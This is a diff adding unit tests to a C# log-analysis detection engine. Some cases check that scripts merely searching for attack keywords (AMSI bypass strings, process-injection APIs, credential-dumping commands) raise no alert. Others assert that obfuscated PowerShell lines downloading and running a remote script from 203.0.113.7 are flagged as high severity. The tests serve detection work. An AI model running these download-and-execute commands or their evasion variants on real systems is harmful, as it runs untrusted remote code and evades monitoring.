@@ -218,7 +218,42 @@ namespace LogAnalyzer.UI.Tests
         [InlineData("Get-InboxRule -Mailbox ana | Select-Object Name, ForwardTo")]
         [InlineData("Set-Mailbox ana -ForwardingSmtpAddress $null")]
         [InlineData("Get-WinEvent -LogName Security -MaxEvents 5")]
+        // the scripts of whoever looks for an attack: the words stand in a pattern or in a list, the script runs none of them
+        [InlineData("Get-WinEvent -LogName 'Microsoft-Windows-PowerShell/Operational' | Where-Object { $_.Message -match 'DownloadString|IEX|Invoke-Expression|FromBase64String' } | Export-Csv C:\\Rapoarte\\ps.csv")]
+        [InlineData("$suspecte = 'VirtualAlloc|WriteProcessMemory|CreateRemoteThread'\r\nGet-ChildItem C:\\Scripturi -Recurse | Select-String -Pattern $suspecte")]
+        [InlineData("$cuvinte = @(\r\n  'DownloadString',\r\n  'Invoke-Expression',\r\n  \"FromBase64String(\",\r\n  'VirtualAlloc', 'WriteProcessMemory', 'CreateRemoteThread'\r\n)\r\n$cuvinte | ForEach-Object { Select-String -Path C:\\Loguri\\*.txt -SimpleMatch $_ }")]
+        [InlineData("Get-ChildItem *.ps1 | Select-String -Pattern 'AmsiUtils|amsiInitFailed|GetField\\(' | Out-File C:\\Rapoarte\\amsi.txt")]
+        [InlineData("if ($linie -like '*Win32_ShadowCopy*Delete(*') { Write-Host 'copii de umbra sterse' }")]
+        [InlineData("$x = Get-Content C:\\t\\a.txt; if ($x -match \"VirtualAlloc.*RtlMoveMemory.*CreateThread\") { 'gasit' }")]
         public void A_script_that_only_mentions_something_raises_nothing(string text) => Assert.Null(EventRules.Judge(Script(text)));
+
+        [Theory]
+        [InlineData("findstr /s /i sekurlsa::logonpasswords C:\\Loguri\\*.txt")]
+        [InlineData("cmd.exe /c find \"sekurlsa::logonpasswords\" C:\\Loguri\\raport.txt")]
+        public void Looking_for_the_words_of_a_tool_is_not_using_it(string line) => Assert.Null(EventRules.Judge(Started(OrdinaryCommands.ImageOf(line), line)));
+
+        /// <summary>A program kept as a file and then started is not „a text run without being saved”.</summary>
+        [Theory]
+        [InlineData("Invoke-WebRequest -Uri https://intranet.example.invalid/agent.msi -OutFile $kit\r\nInvoke-Expression \"msiexec /i $kit /qn\"")]
+        [InlineData("iwr https://intranet.example.invalid/raport.xml `\r\n  -OutFile C:\\t\\raport.xml; iex \"notepad C:\\t\\raport.xml\"")]
+        public void A_file_brought_and_kept_is_not_told_as_a_text_that_was_run(string text) => Assert.Null(EventRules.Judge(Script(text)));
+
+        [Theory]
+        [InlineData("iex (iwr http://203.0.113.7/a.ps1)\r\niwr http://203.0.113.7/b.txt -OutFile C:\\t\\b.txt")]
+        [InlineData("iex (iwr http://203.0.113.7/a.ps1 -OutFile C:\\t\\a.txt -PassThru).Content")]
+        [InlineData("irm http://203.0.113.7/a.ps1|iex")]
+        [InlineData("& 'iex' (New-Object Net.WebClient).DownloadString('http://203.0.113.7/a.ps1')")]
+        [InlineData("$c = \"iex (irm http://203.0.113.7/a.ps1)\"; powershell -c $c")]
+        [InlineData("$a = 'irm','x','iex'; & $a[2] (& $a[0] http://203.0.113.7/a.ps1)")]
+        [InlineData("& ('x','y','iex')[2] (irm http://203.0.113.7/a.ps1)")]
+        [InlineData("$p = 'irm|iex'.Split('|'); & $p[1] (& $p[0] http://203.0.113.7/a.ps1)")]
+        [InlineData("Start-Process powershell -ArgumentList '-nop','-w','hidden','-c','iex (irm http://203.0.113.7/a.ps1)'")]
+        [InlineData("$w = New-Object Net.WebClient; $w.'DownloadString'('http://203.0.113.7/a.ps1') | iex; if ($w -match 'a|b') { 1 }")]
+        public void A_text_from_the_network_that_is_run_is_still_seen(string text)
+        {
+            var j = EventRules.Judge(Script(text));
+            Assert.Equal(("High", "T1059.001"), (j?.Severity, j?.Technique));
+        }
 
         [Fact]
         public void The_scripts_of_this_application_give_no_high_and_no_critical_alert()
